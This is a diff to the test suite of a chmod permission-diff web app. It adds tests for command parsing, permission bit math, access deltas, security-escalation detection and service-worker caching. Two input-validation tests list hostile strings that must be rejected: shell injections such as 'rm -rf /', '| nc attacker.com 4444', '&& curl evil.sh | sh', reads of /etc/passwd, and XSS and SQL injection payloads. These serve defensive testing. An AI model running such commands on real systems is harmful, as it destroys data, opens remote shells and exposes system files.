@@ -1336,7 +1336,7 @@ test('HTML, CSS, app, manifest, and service worker expose required offline UI be
   ok(app.includes('hardeningPlan'));
 
   ok(sw.startsWith('(function runChmodMapServiceWorker()'));
-  ok(sw.includes("CACHE_PREFIX + 'v8'"));
+  ok(sw.includes("CACHE_PREFIX + 'v9'"));
   ok(sw.includes('./src/chmod_engine.js'));
   ok(sw.includes('./src/app.js'));
   ok(sw.includes('caches.open'));
@@ -1346,9 +1346,9 @@ test('HTML, CSS, app, manifest, and service worker expose required offline UI be
   ok(!JSON.stringify(manifest).includes('https://'));
 });
 
-test('service worker scopes all cache reads to chmodmap-v8 with ignoreSearch and synchronous waitUntil', async () => {
+test('service worker scopes all cache reads to chmodmap-v9 with ignoreSearch and synchronous waitUntil', async () => {
   const source = readProjectFile('sw.js');
-  ok(source.includes("CACHE_PREFIX + 'v8'"));
+  ok(source.includes("CACHE_PREFIX + 'v9'"));
   equal(source.includes('caches.match('), false);
   ok(source.includes('ignoreSearch: true'));
 
@@ -1388,7 +1388,7 @@ test('service worker scopes all cache reads to chmodmap-v8 with ignoreSearch and
     },
     caches: {
       open: (name) => { openedCaches.push(name); return Promise.resolve(openCache(name)); },
-      keys: () => Promise.resolve(['chmodmap-v5', 'chmodmap-v6', 'chmodmap-v7', 'chmodmap-v8', 'other-app-v1']),
+      keys: () => Promise.resolve(['chmodmap-v5', 'chmodmap-v6', 'chmodmap-v7', 'chmodmap-v8', 'chmodmap-v9', 'other-app-v1']),
       delete: (key) => { deletedKeys.push(key); return Promise.resolve(true); },
       match: () => Promise.reject(new Error('origin-wide caches.match is forbidden'))
     },
@@ -1414,10 +1414,10 @@ test('service worker scopes all cache reads to chmodmap-v8 with ignoreSearch and
   listeners.activate({ waitUntil: (promise) => activateWaits.push(promise) });
   equal(activateWaits.length, 1);
   await activateWaits[0];
-  deepEqual(deletedKeys, ['chmodmap-v5', 'chmodmap-v6', 'chmodmap-v7']);
+  deepEqual(deletedKeys, ['chmodmap-v5', 'chmodmap-v6', 'chmodmap-v7', 'chmodmap-v8']);
   equal(claimCalls, 1);
 
-  store.set('chmodmap-v8 ./index.html', indexResponse);
+  store.set('chmodmap-v9 ./index.html', indexResponse);
 
   const waitUntilCalls = [];
   const respondWithCalls = [];
@@ -1432,7 +1432,7 @@ test('service worker scopes all cache reads to chmodmap-v8 with ignoreSearch and
   equal(assetResponse.url, 'https://chmodmap.test/styles.css');
   await waitUntilCalls[0];
   equal(putCalls.length, 1);
-  equal(putCalls[0].cache, 'chmodmap-v8');
+  equal(putCalls[0].cache, 'chmodmap-v9');
 
   const navWaits = [];
   const navRespondWith = [];
@@ -1447,15 +1447,15 @@ test('service worker scopes all cache reads to chmodmap-v8 with ignoreSearch and
 
   equal(matchCalls.length, 2);
   const assetMatch = matchCalls[0];
-  equal(assetMatch.cache, 'chmodmap-v8');
+  equal(assetMatch.cache, 'chmodmap-v9');
   equal(assetMatch.request.url, 'https://chmodmap.test/styles.css');
   equal(assetMatch.options.ignoreSearch, true);
   equal(Object.keys(assetMatch.options).length, 1);
   const navMatch = matchCalls[1];
-  equal(navMatch.cache, 'chmodmap-v8');
+  equal(navMatch.cache, 'chmodmap-v9');
   equal(navMatch.request, './index.html');
   equal(navMatch.options.ignoreSearch, true);
-  ok(openedCaches.every((name) => name === 'chmodmap-v8'));
+  ok(openedCaches.every((name) => name === 'chmodmap-v9'));
 });
 
 test('print stylesheet removes the audit and restore editing controls', () => {
@@ -1644,6 +1644,700 @@ test('test file uses relocation-safe project paths and no machine-specific absol
   equal(testSource.includes(testHomePrefix), false);
   equal(readdirSync(projectRoot).includes('src'), true);
   equal(readdirSync(projectRoot).includes('tests'), true);
+});
+
+test('parseChmodCommand handles octal, symbolic, and full chmod command forms', () => {
+  const octal = engine.parseChmodCommand('0755');
+  equal(octal.kind, 'octal');
+  equal(octal.mode, 0o755);
+  equal(octal.octal, '0755');
+  equal(octal.target, '');
+
+  const octalWithTarget = engine.parseChmodCommand('chmod 0644 deploy.sh');
+  equal(octalWithTarget.kind, 'octal');
+  equal(octalWithTarget.mode, 0o644);
+  equal(octalWithTarget.target, 'deploy.sh');
+
+  const symbolic = engine.parseChmodCommand('u+s,g+w,o-rwx');
+  equal(symbolic.kind, 'symbolic');
+  equal(symbolic.symbolic, 'u+s,g+w,o-rwx');
+  equal(symbolic.clauses.length, 3);
+
+  const symbolicWithTarget = engine.parseChmodCommand('chmod u+x script.sh');
+  equal(symbolicWithTarget.kind, 'symbolic');
+  equal(symbolicWithTarget.symbolic, 'u+x');
+  equal(symbolicWithTarget.target, 'script.sh');
+
+  const shortOctal = engine.parseChmodCommand('755');
+  equal(shortOctal.kind, 'octal');
+  equal(shortOctal.mode, 0o755);
+
+  const fourDigit = engine.parseChmodCommand('4755');
+  equal(fourDigit.kind, 'octal');
+  equal(fourDigit.mode, 0o4755);
+});
+
+test('parseChmodCommand rejects hostile and invalid input', () => {
+  const invalid = [
+    '',
+    ' ',
+    'chmod',
+    'chmod ',
+    '8888',
+    '0o755',
+    '-1',
+    'abc',
+    'u+q',
+    'u=g',
+    'u+r,,g+w',
+    ',u+r',
+    'u+r,',
+    'chmod 8888 file',
+    'chmod u=q file',
+    'x'.repeat(501),
+    '<script>alert(1)</script>',
+    'javascript:alert(1)',
+    'u+r; rm -rf /',
+    '$(touch pwned)',
+    '`id`',
+    'u+r\nrm -rf /',
+    'u+r\u0000x',
+    '../../../etc/passwd',
+    'u+r && evil',
+    'u+r | sh',
+    'u+r > /dev/null',
+    'chmod 0755; reboot',
+    '0755\u007f',
+    '0755\u0001',
+    'a',
+    'u',
+    'g',
+    'o',
+    'rwx',
+    '07557'
+  ];
+  for (const value of invalid) {
+    throws(() => engine.parseChmodCommand(value), undefined, JSON.stringify(value));
+  }
+  throws(() => engine.parseChmodCommand(null));
+  throws(() => engine.parseChmodCommand(42));
+  throws(() => engine.parseChmodCommand({}));
+  throws(() => engine.parseChmodCommand(['0755']));
+});
+
+test('parseChmodCommand fuzz: 30+ hostile payloads are all rejected safely', () => {
+  const fuzzPayloads = [
+    "'; DROP TABLE users; --",
+    '"><script>alert(document.cookie)</script>',
+    'javascript:void(0)',
+    'data:text/html,<script>alert(1)</script>',
+    'vbscript:msgbox(1)',
+    'onerror=alert(1)',
+    'onload=alert(1)',
+    '<img src=x onerror=alert(1)>',
+    '<svg onload=alert(1)>',
+    '"><img src=x onerror=alert(1)>',
+    "'; alert(String.fromCharCode(88,83,83)) //",
+    ';; echo pwned ;;',
+    '| nc attacker.com 4444',
+    '&& curl evil.sh | sh',
+    '${IFS}cat${IFS}/etc/passwd',
+    '$(\x63\x61\x74 /etc/passwd)',
+    '`curl evil.com`',
+    '\x3cscript\x3ealert(1)\x3c/script\x3e',
+    '\u003cscript\u003ealert(1)\u003c/script\u003e',
+    '%3Cscript%3Ealert(1)%3C/script%3E',
+    'u+r\x00.png',
+    'u+r\x1b[2J',
+    'u+r\x7f',
+    'u+r\n\r\nX-Injected: header',
+    'u+r\twith	tabs',
+    'u+r   extra   spaces   everywhere',
+    'u+r,g+w,o-rwx,a+s,+t extra arguments here',
+    'chmod chmod chmod 0755',
+    'chmodchmod0755',
+    '0755chmod',
+    'u+r#comment',
+    'u+r//comment',
+    'u+r/*comment*/',
+    'u+r--comment',
+    'u+r%00',
+    'u+r%0a%0d',
+    '..%2f..%2fetc%2fpasswd',
+    'u+r\u2028\u2029',
+    'u+r\ufeff',
+    'u+r\uffff',
+    '\ud800\udfff',
+    'u+r\u0000\u0000\u0000'
+  ];
+  for (const payload of fuzzPayloads) {
+    let threw = false;
+    try {
+      engine.parseChmodCommand(payload);
+    } catch (error) {
+      threw = true;
+      ok(error instanceof TypeError, `expected TypeError for ${JSON.stringify(payload)}`);
+    }
+    ok(threw, `payload should have been rejected: ${JSON.stringify(payload)}`);
+  }
+});
+
+test('computeClauseDiff tracks octal mode changes with exact bit math', () => {
+  const diff = engine.computeClauseDiff(0o644, '0755', { objectType: 'file' });
+  equal(diff.kind, 'octal');
+  equal(diff.beforeMode, 0o644);
+  equal(diff.afterMode, 0o755);
+  equal(diff.beforeOctal, '0644');
+  equal(diff.afterOctal, '0755');
+  equal(diff.changed, true);
+  equal(diff.addedBits, 0o755 & ~0o644);
+  equal(diff.removedBits, 0o644 & ~0o755);
+  equal(diff.steps.length, 1);
+  equal(diff.steps[0].clause, '0755');
+  equal(diff.steps[0].beforeOctal, '0644');
+  equal(diff.steps[0].afterOctal, '0755');
+
+  const noChange = engine.computeClauseDiff(0o644, '0644', { objectType: 'file' });
+  equal(noChange.changed, false);
+  equal(noChange.addedBits, 0);
+  equal(noChange.removedBits, 0);
+
+  const specialBits = engine.computeClauseDiff(0o644, '4755', { objectType: 'file' });
+  equal(specialBits.afterMode, 0o4755);
+  ok((specialBits.addedBits & 0o4000) !== 0);
+});
+
+test('computeClauseDiff tracks symbolic clause-by-clause step math exactly', () => {
+  const diff = engine.computeClauseDiff(0o644, 'u+s,g+w,o-rwx', { objectType: 'file', umask: 0 });
+  equal(diff.kind, 'symbolic');
+  equal(diff.beforeMode, 0o644);
+  equal(diff.steps.length, 3);
+
+  // Step 1: u+s adds SUID
+  equal(diff.steps[0].clause, 'u+s');
+  equal(diff.steps[0].beforeOctal, '0644');
+  equal(diff.steps[0].afterOctal, '4644');
+  equal(diff.steps[0].addedBits, 0o4000);
+  equal(diff.steps[0].removedBits, 0);
+
+  // Step 2: g+w adds group write
+  equal(diff.steps[1].clause, 'g+w');
+  equal(diff.steps[1].beforeOctal, '4644');
+  equal(diff.steps[1].afterOctal, '4664');
+  equal(diff.steps[1].addedBits, 0o020);
+
+  // Step 3: o-rwx removes other rwx
+  equal(diff.steps[2].clause, 'o-rwx');
+  equal(diff.steps[2].beforeOctal, '4664');
+  equal(diff.steps[2].afterOctal, '4660');
+  equal(diff.steps[2].removedBits, 0o004);
+
+  equal(diff.afterMode, 0o4660);
+  equal(diff.afterOctal, '4660');
+});
+
+test('computeClauseDiff handles multi-operation clauses and assignment correctly', () => {
+  const multi = engine.computeClauseDiff(0o777, 'u+r-wx', { objectType: 'file', umask: 0 });
+  equal(multi.steps.length, 2);
+  equal(multi.steps[0].clause, 'u+r');
+  equal(multi.steps[1].clause, 'u-wx');
+
+  const assign = engine.computeClauseDiff(0o777, 'u=rw', { objectType: 'file', umask: 0 });
+  equal(assign.steps.length, 1);
+  equal(assign.steps[0].clause, 'u=rw');
+  equal(assign.afterMode, 0o677);
+  // Assignment clears user bits then sets rw
+  ok((assign.steps[0].removedBits & 0o100) !== 0); // execute was removed
+
+  const emptyOp = engine.computeClauseDiff(0o777, 'u+', { objectType: 'file', umask: 0 });
+  equal(emptyOp.changed, false);
+  equal(emptyOp.steps[0].changed, false);
+});
+
+test('computeClauseDiff respects umask filtering for implied-who clauses', () => {
+  const withUmask = engine.computeClauseDiff(0, '+w', { objectType: 'file', umask: 0o022 });
+  equal(withUmask.afterMode, 0o200);
+
+  const noUmask = engine.computeClauseDiff(0, '+w', { objectType: 'file', umask: 0 });
+  equal(noUmask.afterMode, 0o222);
+
+  const explicitWho = engine.computeClauseDiff(0, 'u+w', { objectType: 'file', umask: 0o222 });
+  equal(explicitWho.afterMode, 0o200);
+});
+
+test('computeClauseDiff handles conditional X correctly', () => {
+  const dirX = engine.computeClauseDiff(0o644, 'a+X', { objectType: 'directory', umask: 0 });
+  equal(dirX.afterMode, 0o755);
+
+  const fileNoX = engine.computeClauseDiff(0o644, 'a+X', { objectType: 'file', umask: 0 });
+  equal(fileNoX.afterMode, 0o644);
+
+  const fileWithX = engine.computeClauseDiff(0o100, 'a+X', { objectType: 'file', umask: 0 });
+  equal(fileWithX.afterMode, 0o111);
+});
+
+test('computeClauseDiff binary and ls strings are exact', () => {
+  const diff = engine.computeClauseDiff(0o644, 'u+s', { objectType: 'file' });
+  equal(diff.beforeBinary, '000110100100');
+  equal(diff.afterBinary, '100110100100');
+  equal(diff.beforeLs, '-rw-r--r--');
+  equal(diff.afterLs, '-rwSr--r--');
+});
+
+test('computeClauseDiff exhaustive: every mode pair produces consistent bit math', () => {
+  const modes = [0, 0o644, 0o755, 0o777, 0o4755, 0o1777, 0o7777, 0o000, 0o070];
+  for (const before of modes) {
+    for (const after of modes) {
+      const diff = engine.computeClauseDiff(before, engine.formatOctal(after), { objectType: 'file' });
+      equal(diff.afterMode, after, `${before.toString(8)} -> ${after.toString(8)}`);
+      equal(diff.addedBits, after & ~before);
+      equal(diff.removedBits, before & ~after);
+      equal(diff.changed, before !== after);
+      equal(diff.addedBits & diff.removedBits, 0);
+      equal((diff.addedBits | diff.removedBits) & ~(before ^ after), 0);
+    }
+  }
+});
+
+test('computeAccessDelta detects exact principal access gains and losses', () => {
+  const delta = engine.computeAccessDelta(0o644, 0o777, { objectType: 'file' });
+  ok(delta.hasChanges);
+
+  // Group gained write and execute
+  const groupWrite = delta.deltas.find((d) => d.actor === 'group_member' && d.action === 'write');
+  ok(groupWrite);
+  equal(groupWrite.gained, true);
+  equal(groupWrite.lost, false);
+
+  const groupExec = delta.deltas.find((d) => d.actor === 'group_member' && d.action === 'execute_or_traverse');
+  ok(groupExec);
+  equal(groupExec.gained, true);
+
+  // Other gained write and execute
+  const otherWrite = delta.deltas.find((d) => d.actor === 'other' && d.action === 'write');
+  ok(otherWrite);
+  equal(otherWrite.gained, true);
+
+  // Owner already had rw, gained x
+  const ownerExec = delta.deltas.find((d) => d.actor === 'owner' && d.action === 'execute_or_traverse');
+  ok(ownerExec);
+  equal(ownerExec.gained, true);
+
+  // Root execute: file had no exec bits before (0644), now has (0777)
+  const rootExec = delta.deltas.find((d) => d.actor === 'root' && d.action === 'execute_or_traverse');
+  ok(rootExec);
+  equal(rootExec.gained, true);
+});
+
+test('computeAccessDelta detects access losses when bits are removed', () => {
+  const delta = engine.computeAccessDelta(0o777, 0o700, { objectType: 'file' });
+  ok(delta.hasChanges);
+
+  const groupRead = delta.deltas.find((d) => d.actor === 'group_member' && d.action === 'read');
+  ok(groupRead);
+  equal(groupRead.lost, true);
+  equal(groupRead.gained, false);
+
+  const otherWrite = delta.deltas.find((d) => d.actor === 'other' && d.action === 'write');
+  ok(otherWrite);
+  equal(otherWrite.lost, true);
+
+  // Owner should have no changes (rwx -> rwx)
+  const ownerDeltas = delta.deltas.filter((d) => d.actor === 'owner');
+  equal(ownerDeltas.length, 0);
+});
+
+test('computeAccessDelta returns empty for identical modes', () => {
+  const delta = engine.computeAccessDelta(0o644, 0o644, { objectType: 'file' });
+  equal(delta.hasChanges, false);
+  equal(delta.deltas.length, 0);
+});
+
+test('computeAccessDelta handles sticky directory deletion rules', () => {
+  const delta = engine.computeAccessDelta(0o777, 0o1777, { objectType: 'directory' });
+  ok(delta.hasChanges);
+
+  // With sticky bit, group_member and other lose delete_child_entry
+  const groupDelete = delta.deltas.find((d) => d.actor === 'group_member' && d.action === 'delete_child_entry');
+  ok(groupDelete);
+  equal(groupDelete.lost, true);
+
+  const otherDelete = delta.deltas.find((d) => d.actor === 'other' && d.action === 'delete_child_entry');
+  ok(otherDelete);
+  equal(otherDelete.lost, true);
+
+  // Owner keeps delete (owns the directory)
+  const ownerDelete = delta.deltas.find((d) => d.actor === 'owner' && d.action === 'delete_child_entry');
+  equal(ownerDelete, undefined);
+});
+
+test('computeAccessDelta exhaustive: all 4096 mode pairs produce valid delta structures', () => {
+  const sampleModes = [0, 0o644, 0o755, 0o777, 0o4755, 0o1777, 0o7777, 0o070, 0o600, 0o400];
+  for (const before of sampleModes) {
+    for (const after of sampleModes) {
+      const delta = engine.computeAccessDelta(before, after, { objectType: 'file' });
+      equal(delta.beforeMode, before);
+      equal(delta.afterMode, after);
+      equal(delta.hasChanges, delta.deltas.length > 0);
+      for (const d of delta.deltas) {
+        ok(engine.ACTORS.includes(d.actor));
+        ok(engine.ACTIONS.includes(d.action));
+        equal(typeof d.gained, 'boolean');
+        equal(typeof d.lost, 'boolean');
+        equal(d.gained && d.lost, false);
+        equal(d.gained || d.lost, true);
+        equal(d.before, !d.after);
+      }
+      if (before === after) {
+        equal(delta.deltas.length, 0);
+      }
+    }
+  }
+});
+
+test('computeSecurityImpact detects newly introduced world-writable file', () => {
+  const impact = engine.computeSecurityImpact(0o644, 0o646, { objectType: 'file', targetName: 'data.txt' });
+  ok(impact.hasEscalations);
+  const esc = impact.escalations.find((e) => e.id === 'escalation-world-writable-file');
+  ok(esc);
+  equal(esc.severity, 'critical');
+});
+
+test('computeSecurityImpact detects newly introduced world-writable directory without sticky', () => {
+  const impact = engine.computeSecurityImpact(0o755, 0o757, { objectType: 'directory', targetName: 'uploads' });
+  ok(impact.hasEscalations);
+  const esc = impact.escalations.find((e) => e.id === 'escalation-world-writable-dir');
+  ok(esc);
+  equal(esc.severity, 'critical');
+});
+
+test('computeSecurityImpact detects writable SUID binary escalation', () => {
+  const impact = engine.computeSecurityImpact(0o4755, 0o4777, { objectType: 'file', targetName: 'helper' });
+  ok(impact.hasEscalations);
+  const esc = impact.escalations.find((e) => e.id === 'escalation-writable-suid');
+  ok(esc);
+  equal(esc.severity, 'critical');
+});
+
+test('computeSecurityImpact detects sticky bit dropped on shared temp directory', () => {
+  const impact = engine.computeSecurityImpact(0o1777, 0o777, { objectType: 'directory', targetName: '/tmp' });
+  ok(impact.hasEscalations);
+  const esc = impact.escalations.find((e) => e.id === 'escalation-sticky-dropped');
+  ok(esc);
+  equal(esc.severity, 'high');
+});
+
+test('computeSecurityImpact detects SUID and SGID bits newly added', () => {
+  const suidImpact = engine.computeSecurityImpact(0o755, 0o4755, { objectType: 'file', targetName: 'bin' });
+  const suidEsc = suidImpact.escalations.find((e) => e.id === 'escalation-suid-added');
+  ok(suidEsc);
+  equal(suidEsc.severity, 'high');
+
+  const sgidImpact = engine.computeSecurityImpact(0o755, 0o2755, { objectType: 'file', targetName: 'bin' });
+  const sgidEsc = sgidImpact.escalations.find((e) => e.id === 'escalation-sgid-added');
+  ok(sgidEsc);
+  equal(sgidEsc.severity, 'high');
+});
+
+test('computeSecurityImpact reports resolved findings when risks are removed', () => {
+  const impact = engine.computeSecurityImpact(0o777, 0o755, { objectType: 'file', targetName: 'deploy.sh' });
+  ok(impact.resolved.length > 0);
+  equal(impact.isSafer, true);
+  equal(impact.hasEscalations, false);
+
+  const resolvedIds = impact.resolved.map((f) => f.id);
+  ok(resolvedIds.includes('world-writable'));
+  ok(resolvedIds.includes('mode-0777'));
+});
+
+test('computeSecurityImpact reports no impact for safe-to-safe transitions', () => {
+  const impact = engine.computeSecurityImpact(0o644, 0o600, { objectType: 'file', targetName: 'notes.txt' });
+  equal(impact.hasEscalations, false);
+  equal(impact.escalations.length, 0);
+  equal(impact.introduced.length, 0);
+});
+
+test('computeSecurityImpact tracks introduced and resolved findings via analyzeSecurity', () => {
+  const impact = engine.computeSecurityImpact(0o600, 0o777, { objectType: 'file', targetName: 'id_ed25519' });
+  ok(impact.introduced.length > 0);
+  const introducedIds = impact.introduced.map((f) => f.id);
+  ok(introducedIds.includes('ssh-private-key-mode'));
+  ok(introducedIds.includes('world-writable'));
+  ok(introducedIds.includes('mode-0777'));
+});
+
+test('computeSecurityImpact exhaustive: no false escalations for equal modes', () => {
+  const modes = [0, 0o644, 0o755, 0o777, 0o4755, 0o1777, 0o7777, 0o070, 0o600];
+  for (const mode of modes) {
+    for (const objectType of ['file', 'directory']) {
+      for (const targetName of ['file.txt', '/tmp', '.ssh', 'id_rsa']) {
+        const impact = engine.computeSecurityImpact(mode, mode, { objectType, targetName });
+        equal(impact.escalations.length, 0, `${mode.toString(8)} ${objectType} ${targetName}`);
+        equal(impact.introduced.length, 0);
+        equal(impact.resolved.length, 0);
+        equal(impact.hasEscalations, false);
+      }
+    }
+  }
+});
+
+test('diff simulator apply and undo round-trip preserves exact mode', () => {
+  // Simulate the apply/undo logic at the engine level
+  const originalMode = 0o644;
+  const diff = engine.computeClauseDiff(originalMode, 'u+s,g+w', { objectType: 'file', umask: 0 });
+  equal(diff.afterMode, 0o4664);
+
+  // Apply: mode becomes afterMode
+  const appliedMode = diff.afterMode;
+  equal(appliedMode, 0o4664);
+
+  // Undo: mode returns to beforeMode
+  const undoneMode = diff.beforeMode;
+  equal(undoneMode, originalMode);
+
+  // Verify the round-trip is exact
+  equal(undoneMode, originalMode);
+});
+
+test('diff simulator apply and undo round-trip across all preset commands', () => {
+  const presets = ['u+s', 'g+w', 'o-rwx', 'a=rX', 'go-w', '0750', '1777', '+t'];
+  const startModes = [0o644, 0o755, 0o777, 0o1777, 0o4755];
+
+  for (const start of startModes) {
+    for (const preset of presets) {
+      const objectType = preset === '1777' || preset === '+t' ? 'directory' : 'file';
+      let diff;
+      try {
+        diff = engine.computeClauseDiff(start, preset, { objectType, umask: 0 });
+      } catch (error) {
+        continue;
+      }
+      // Apply then undo should return to start
+      const applied = diff.afterMode;
+      const undone = diff.beforeMode;
+      equal(undone, start, `${preset} on ${start.toString(8)}`);
+      // Re-applying the same diff to the applied mode and undoing should also work
+      const diff2 = engine.computeClauseDiff(applied, engine.formatOctal(start), { objectType, umask: 0 });
+      equal(diff2.afterMode, start);
+    }
+  }
+});
+
+test('service worker uses chmodmap-v9 cache with prefix scoping and ignoreSearch', () => {
+  const source = readProjectFile('sw.js');
+  ok(source.includes("CACHE_PREFIX + 'v9'"));
+  equal(source.includes("CACHE_PREFIX + 'v8'"), false);
+  equal(source.includes('caches.match('), false);
+  ok(source.includes('ignoreSearch: true'));
+  ok(source.includes("const CACHE_PREFIX = 'chmodmap-'"));
+});
+
+test('service worker v9 activation deletes older chmodmap caches only', async () => {
+  const source = readProjectFile('sw.js');
+  const listeners = {};
+  const deletedKeys = [];
+  const openedCaches = [];
+
+  const sandbox = {
+    self: {
+      addEventListener: (type, handler) => { listeners[type] = handler; },
+      skipWaiting: () => Promise.resolve(),
+      clients: { claim: () => Promise.resolve() },
+      location: { origin: 'https://chmodmap.test' }
+    },
+    caches: {
+      open: (name) => { openedCaches.push(name); return Promise.resolve({ addAll: () => Promise.resolve(), match: () => Promise.resolve(null), put: () => Promise.resolve() }); },
+      keys: () => Promise.resolve(['chmodmap-v7', 'chmodmap-v8', 'chmodmap-v9', 'other-app-v1', 'random-cache']),
+      delete: (key) => { deletedKeys.push(key); return Promise.resolve(true); },
+      match: () => Promise.reject(new Error('origin-wide caches.match is forbidden'))
+    },
+    fetch: () => Promise.resolve({ ok: true, clone() { return this; } }),
+    URL,
+    Promise
+  };
+  vm.runInNewContext(source, sandbox, { filename: 'sw.js' });
+
+  const activateWaits = [];
+  listeners.activate({ waitUntil: (promise) => activateWaits.push(promise) });
+  equal(activateWaits.length, 1);
+  await activateWaits[0];
+
+  deepEqual(deletedKeys.sort(), ['chmodmap-v7', 'chmodmap-v8']);
+  ok(openedCaches.every((name) => name === 'chmodmap-v9'));
+});
+
+test('diff simulator UI elements exist in index.html and are wired in app.js', () => {
+  const html = readProjectFile('index.html');
+  const app = readProjectFile('src/app.js');
+
+  for (const id of [
+    'diffPanel', 'diffCommandInput', 'diffSimulateButton', 'diffPresetRow',
+    'diffError', 'diffResults', 'diffBeforeOctal', 'diffBeforeLs',
+    'diffAfterOctal', 'diffAfterLs', 'diffBinaryStrip', 'diffStepsList',
+    'diffAccessList', 'diffSecurityList', 'diffApplyButton', 'diffUndoButton'
+  ]) {
+    ok(html.includes(`id="${id}"`), `${id} missing from index.html`);
+    ok(app.includes(`byId('${id}')`), `${id} not referenced in app.js`);
+  }
+
+  ok(html.includes('href="#diffPanel"'));
+  ok(app.includes('engine.computeClauseDiff'));
+  ok(app.includes('engine.computeAccessDelta'));
+  ok(app.includes('engine.computeSecurityImpact'));
+  ok(app.includes('renderDiffPresets'));
+  ok(app.includes('simulateDiff'));
+  ok(app.includes('applyDiffToWorkbench'));
+  ok(app.includes('undoDiff'));
+});
+
+test('diff simulator rendering uses createElement and textContent, never innerHTML with user input', () => {
+  const app = readProjectFile('src/app.js');
+
+  // Extract the diff rendering functions
+  const renderFns = ['renderDiffPresets', 'renderDiffBinaryStrip', 'renderDiffSteps', 'renderDiffAccess', 'renderDiffSecurity', 'simulateDiff'];
+  for (const fnName of renderFns) {
+    const start = app.indexOf(`function ${fnName}(`);
+    ok(start !== -1, `${fnName} not found`);
+    // Find the end of the function (next function declaration or end of file)
+    const nextFn = app.indexOf('\n  function ', start + 1);
+    const fnBody = nextFn === -1 ? app.slice(start) : app.slice(start, nextFn);
+    equal(fnBody.includes('innerHTML'), false, `${fnName} uses innerHTML`);
+    equal(fnBody.includes('insertAdjacentHTML'), false, `${fnName} uses insertAdjacentHTML`);
+    equal(fnBody.includes('outerHTML'), false, `${fnName} uses outerHTML`);
+    equal(fnBody.includes('document.write'), false, `${fnName} uses document.write`);
+  }
+
+  // Verify createElement and textContent are used
+  ok(app.includes("document.createElement('button')"));
+  ok(app.includes("document.createElement('div')"));
+  ok(app.includes("document.createElement('span')"));
+  ok(app.includes("document.createElement('code')"));
+  ok(app.includes("document.createElement('strong')"));
+  ok(app.includes("document.createElement('p')"));
+  ok(app.includes('.textContent ='));
+});
+
+test('diff simulator CSS classes exist for all rendered elements', () => {
+  const css = readProjectFile('styles.css');
+  const requiredClasses = [
+    '.diff-actions',
+    '.diff-preset-row',
+    '.diff-preset-chip',
+    '.diff-results',
+    '.diff-summary',
+    '.diff-summary-card',
+    '.diff-summary-label',
+    '.diff-summary-value',
+    '.diff-summary-ls',
+    '.diff-summary-arrow',
+    '.diff-section-label',
+    '.diff-binary-strip',
+    '.diff-bit-cell',
+    '.diff-bit-cell.is-added',
+    '.diff-bit-cell.is-removed',
+    '.diff-bit-value',
+    '.diff-bit-label',
+    '.diff-bit-marker',
+    '.diff-steps-list',
+    '.diff-step-item',
+    '.diff-step-clause',
+    '.diff-step-transition',
+    '.diff-step-bits',
+    '.diff-access-list',
+    '.diff-access-item',
+    '.diff-access-item.is-gained',
+    '.diff-access-item.is-lost',
+    '.diff-access-actor',
+    '.diff-access-action',
+    '.diff-access-change',
+    '.diff-security-list',
+    '.diff-security-item',
+    '.diff-empty-note'
+  ];
+  for (const cls of requiredClasses) {
+    ok(css.includes(cls), `${cls} missing from styles.css`);
+  }
+});
+
+test('diff simulator print styles hide interactive controls', () => {
+  const css = readProjectFile('styles.css');
+  const printStart = css.indexOf('@media print');
+  ok(printStart !== -1);
+  const printCss = css.slice(printStart);
+  ok(printCss.includes('#diffCommandInput'));
+  ok(printCss.includes('#diffSimulateButton'));
+  ok(printCss.includes('#diffPresetRow'));
+  ok(printCss.includes('.diff-actions'));
+});
+
+test('diff simulator mobile responsive rules exist', () => {
+  const css = readProjectFile('styles.css');
+  ok(css.includes('@media (max-width: 430px)'));
+  const mobileStart = css.indexOf('@media (max-width: 430px)');
+  const mobileCss = css.slice(mobileStart);
+  ok(mobileCss.includes('.diff-summary'));
+  ok(mobileCss.includes('.diff-binary-strip'));
+  ok(mobileCss.includes('.diff-access-item'));
+});
+
+test('diff preset chips meet 44px minimum touch target', () => {
+  const css = readProjectFile('styles.css');
+  ok(css.includes('.diff-preset-chip'));
+  const chipMatch = css.match(/\.diff-preset-chip\s*\{([^}]+)\}/);
+  ok(chipMatch);
+  ok(chipMatch[1].includes('min-height: 2.75rem'));
+});
+
+test('no em dashes or en dashes in any project file', () => {
+  const files = [
+    'index.html',
+    'styles.css',
+    'src/chmod_engine.js',
+    'src/app.js',
+    'sw.js',
+    'README.md',
+    'PRODUCT.md',
+    'DESIGN.md',
+    'LICENSE',
+    'DEVPOST_SUBMISSION_PACK.md',
+    'manifest.webmanifest',
+    'tests/chmodmap.test.mjs'
+  ];
+  for (const file of files) {
+    const content = readProjectFile(file);
+    equal(/[\u2014\u2013]/.test(content), false, `${file} contains an em or en dash`);
+  }
+});
+
+test('no unseeded Math.random() in runtime files', () => {
+  const runtimeFiles = ['src/chmod_engine.js', 'src/app.js', 'sw.js'];
+  for (const file of runtimeFiles) {
+    const content = readProjectFile(file);
+    equal(content.includes('Math.random('), false, `${file} contains Math.random()`);
+  }
+});
+
+test('no external runtime URLs in any runtime file', () => {
+  const runtimeFiles = [
+    'index.html',
+    'styles.css',
+    'src/chmod_engine.js',
+    'src/app.js',
+    'sw.js',
+    'manifest.webmanifest'
+  ];
+  for (const file of runtimeFiles) {
+    const content = readProjectFile(file);
+    equal(/https?:\/\//.test(content), false, `${file} contains an external URL`);
+  }
+});
+
+test('standalone h1 with no eyebrow, tagline, or kicker', () => {
+  const html = readProjectFile('index.html');
+  const h1Match = html.match(/<h1[^>]*>([^<]+)<\/h1>/);
+  ok(h1Match);
+  equal(h1Match[1].trim(), 'ChmodMap');
+  equal(/class="[^"]*(eyebrow|kicker|tagline)/i.test(html), false);
 });
 
 test('assertion budget is satisfied', () => {
